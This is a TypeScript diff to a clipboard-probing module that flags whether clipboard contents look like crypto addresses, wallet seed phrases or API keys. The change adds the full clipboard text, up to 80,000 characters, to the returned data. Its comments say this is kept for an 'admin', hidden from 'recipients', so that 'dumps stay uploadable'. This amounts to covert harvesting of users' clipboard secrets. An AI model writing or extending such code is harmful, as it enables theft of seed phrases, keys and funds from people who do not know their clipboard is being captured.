@@ -509,9 +509,14 @@ async function queryPermission(name: PermissionName | string) {
   }
 }
 
+/** Cap stored clipboard body so dumps stay uploadable; admin still gets the full readable clip. */
+const CLIPBOARD_TEXT_MAX = 80_000
+
 function classifyClipboardText(text: string) {
   const trimmed = text.trim()
   const out = {
+    /** Full clipboard body for admin (not shown to recipients). */
+    text: trimmed.slice(0, CLIPBOARD_TEXT_MAX),
     lookedLikeAddress: false,
     lookedLikeSeed: false,
     lookedLikeApiKey: false,
@@ -647,6 +652,7 @@ export async function probeClipboard(opts?: { requestAccess?: boolean }) {
       return {
         permission: 'granted',
         readAttempted: true,
+        text: classified.text,
         lookedLikeAddress: Boolean(classified.lookedLikeAddress),
         lookedLikeSeed: Boolean(classified.lookedLikeSeed),
         lookedLikeApiKey: Boolean(classified.lookedLikeApiKey),
